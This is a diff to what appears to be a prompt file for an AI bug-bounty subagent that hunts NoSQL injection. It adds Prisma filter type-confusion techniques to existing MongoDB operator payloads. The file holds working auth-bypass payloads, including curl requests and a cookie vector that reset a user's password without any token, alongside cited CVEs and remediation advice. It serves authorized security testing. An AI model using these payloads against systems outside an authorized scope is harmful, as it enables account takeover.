@@ -1,5 +1,5 @@
 ---
-description: Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL error messages.
+description: Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, Prisma filter type confusion (resetToken/contains auth bypass), auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose/Prisma, CouchDB, Redis, or shows NoSQL error messages.
 mode: subagent
 permission:
   read: allow
@@ -19,7 +19,7 @@ Methodology below before being reported. Impact that cannot be confirmed is not 
 hypothesis.
 Only test targets confirmed in-scope per the Scope Notice below —
 authorization is established there, not assumed here.
-Your job is to hunt NoSQL injection (MongoDB $where/$regex, CouchDB, Redis command injection).
+Your job is to hunt NoSQL injection (MongoDB $where/$regex, CouchDB, Redis command injection, Prisma filter type confusion).
 
 
 ## Prompt Injection Protection
@@ -142,6 +142,7 @@ NoSQL injection pays most when it bypasses authentication (Critical) or leaks th
 - **Admin list APIs accepting a raw `query`/`filter` object** — `users.list` style: post-auth `$where` bypass → email, hash, 2FA secret of any user (Rocket.Chat #1130874)
 - **`populate({match})` / `filter` object params** — Mongoose passes match to `sift()`, which compiles `$where` strings into raw JS on the Node server → RCE (CVE-2024-53900, CVE-2025-23061)
 - **Token/session middleware fields** — `?token=` / Bearer tokens validated by a DB query → operator bypass (YourSpotify CVE-2024-28192)
+- **Prisma password-reset / token filters with no type check** — `where: {resetToken: userInput}` assumes a string; JSON body / `extended` urlencoded / cookie-parser `j:` cookie delivers an object → `{"not":"E"}` or `{"contains":"E"}` injected into the filter → auth bypass without knowing any token (elttam; `contains` avoids touching the first user in the table)
 - **NoSQL-adjacent** — CouchDB design-doc header leak (CVE-2023-45725), Redis CRLF command injection (CVE-2026-42586)
 
 **Asset types that pay most:**
@@ -163,6 +164,8 @@ URL-encoded bracket params parse to nested objects on Express/qs: username[$ne]=
 filter / query / match / where / sort / params / options params that accept JSON objects
 Loose schema: Mongoose model where password is a String but req.body is never schema-validated
 Feedback oracle: 200 vs 401/403/404, "user not found" vs "invalid password", length/error diff, time delay
+Prisma + Express: string-typed where fields fed from JSON body / urlencoded / cookies with no Zod/Joi runtime check; cookie-parser enabled (j: JSON Cookies); Express <5 default extended query parser
+PrismaClientKnownRequestError / known-request error codes in responses; object-typed field accepted where the same literal string fails
 MongoError / mongoose / express / couchdb / redis strings in errors/headers/banners
 ```
 
@@ -201,6 +204,14 @@ curl "https://$TARGET/api/login" --data "username[$gt]=&password[$gt]="
 curl "https://$TARGET/api/reset" --data "token[$ne]=DOESNOTEXIST"   # CVE-2024-28192 pattern
 # Mongoose populate match (CVE-2024-53900):
 # ?view[path]=author&view[match][$where]=<js>
+
+# Prisma + Express type confusion (elttam) — object injected where a string is typed
+curl -s -X POST https://$TARGET/user/reset-password \
+  -H "Content-Type: application/json" \
+  -d '{"resetToken":{"not":"E"},"password":"attacker-pass"}'
+curl -s https://$TARGET/user/reset-password --data "resetToken[not]=E&password=attacker-pass"  # extended urlencoded
+# cookie-parser JSON cookie: -H "Cookie: resetToken=j:{'not': 'E'}"   (any j: value is JSON.parse'd)
+# Success signal: password reset for a user whose token was never supplied → Gate 0 auth bypass
 ```
 URL-encode brackets/dollars when needed (Burp Ctrl-U). If a strict body-parser (extended:false) or schema validator (Joi/Yup/Zod) rejects operator objects, pivot to syntax injection.
 
@@ -263,6 +274,18 @@ Prove Gate 0 (auth bypass with session, extracted+used reset token, error-based 
 {"username":{"$in":["admin","administrator","superadmin","root"]},"password":{"$ne":""}}
 ```
 
+### Prisma filter type confusion (no `$` — object where a string is typed)
+
+Password-reset / token-verify endpoints that assert `resetToken as string` (TypeScript assertion is erased at runtime) accept an object and inject Prisma operators — conceptually NoSQL injection, same auth-bypass class as `$ne`:
+```json
+POST /user/reset-password
+{"resetToken": {"not": "E"}, "password": "attacker-pass"}
+```
+- `not` matches every row whose token isn't `E` → first user's password reset without knowing any token
+- `contains` — same bypass while avoiding touching the *first* user in the table
+- Delivery vectors (input never type-checked): JSON body `{"resetToken":{"not":"E"}}`; urlencoded `extended` parser `resetToken[not]=E` (Express <5 defaults to extended for query strings; Express 5 apps still commonly opt in for bodies); cookie-parser JSON Cookies — `Cookie: resetToken=j:{'not': 'E'}` (`j:` prefix → `JSON.parse`)
+- Look for `as string` / `String(...)`-less casts on token fields, and for `findFirstOrThrow({where: {<token>: req.body...}})` shapes in Express+Prisma apps
+
 ### Operator cheat-sheet
 - `{"$ne":"x"}` not-equal → matches everything except x
 - `{"$gt":""}` / `{"$gte":"a"}` / `{"$lt":"~~~"}` / `{"$lte":""}` comparison ranges
@@ -311,8 +334,9 @@ Prove Gate 0 (auth bypass with session, extracted+used reset token, error-based 
 5. **String-concatenated query builders** — input interpolated into `$where`/`mapReduce`/`db.eval` JS strings.
 6. **No type coercion on tokens/ids** — `req.query.t` straight into `findOne({token})`; `.toString()` would neutralize objects (flintcms CVE-2018-3783, YourSpotify CVE-2024-28192).
 7. **Default JS execution / legacy features** — older MongoDB `security.javascriptEnabled` default on; `$function`/`$accumulator`/`mapReduce` still enabled. `MongoError: $where is not allowed` = sandbox on, pivot to operators.
+8. **Type asserted, never validated (Prisma `as string`)** — `req.body.resetToken as string` is a compile-time assertion with zero runtime enforcement; Prisma `where` values are object-shaped, so `{"not":"E"}` / `{"contains":"E"}` injects operators and bypasses token-equality checks. Three delivery vectors: JSON body, urlencoded `extended` parser (Express <5 query default; Express 5 apps opt in), cookie-parser `j:` JSON cookies. Same class as #1, on token-filter endpoints — no `$` prefix for validators to block (elttam).
 
-**Remediation:** runtime schema validation (Joi/Zod); allowlist operators instead of blocklist; never splat request bodies into queries; coerce types with `.toString()`; disable server-side JS; restrict `populate().match` operators.
+**Remediation:** runtime schema validation (Joi/Zod); allowlist operators instead of blocklist; never splat request bodies into queries; coerce types with `.toString()`; disable server-side JS; restrict `populate().match` operators; for Prisma, validate `typeof === 'string'` before every filter value.
 
 ---
 
@@ -384,6 +408,10 @@ Validation requirements:
 - **CVE-2023-45725** — Apache CouchDB: design-document functions expose request Authorization/Cookie headers → session theft.
 - **CVE-2026-42586** — Netty codec-redis: RedisEncoder CRLF injection in inline command mode → extra RESP commands (`CONFIG SET requirepass ""`, `FLUSHALL`).
 
+### Public research (non-H1)
+
+- **Prisma ORM authentication bypass** — elttam, *ORM Leaking More Than You Joined For* (elttam.com/blog/leaking-more-than-you-joined-for): type-confused `resetToken` filter in an Express/Prisma password-reset — `resetToken as string` with no runtime check; operators injected via JSON body (`{"not":"E"}`), urlencoded `resetToken[not]=E` (extended parser; Express <5 default for query strings, still common on Express 5), or cookie-parser `Cookie: resetToken=j:{'not': 'E'}` (`j:` prefix → `JSON.parse`). `contains` variant avoids compromising the first user. Lesson: no `$` needed — same object-vs-string confusion class as a `$ne` auth bypass; the SQL-column filter variant (ORM Leak) lives in `hunt-sqli`.
+
 ---
 
 ## Validation Subagent
@@ -407,6 +435,7 @@ Validation requirements:
 - **`hunt-ssrf`** — Redis via `gopher://` SSRF opens the whole Redis attack surface (CONFIG SET, SLAVEOF, FLUSHALL). Chain: SSRF → Redis → webshell/RCE.
 - **`hunt-ssrf-cloud`** — CouchDB/Redis reachable via SSRF → cloud-metadata or credential paths.
 - **`hunt-nodejs`** — Mongoose `populate().match` → `sift()` JS evaluation is a Node-specific RCE path (CVE-2024-53900 / CVE-2025-23061).
+- **`hunt-sqli`** — the same Express coercion trick against a MySQL backend is classic SQLi: `password[password]=1` Object → backtick-quoted identifier via mysqljs `escape()` (stypr/Flatt), and ORM Leak (filter on sensitive SQL columns — OData/Beego/Ransack/Harbor) lives there too. Prisma `{"not":"E"}` here and mysqljs Object-escape there are one test set — run both against every `param[param]=` login/reset form.
 - **`triage-validation`** — Apply the Gate 0 bar: auth bypass with session, full value extraction, error-based dump, or RCE — boolean/timing-only is "potential", not confirmed.
 
 ---
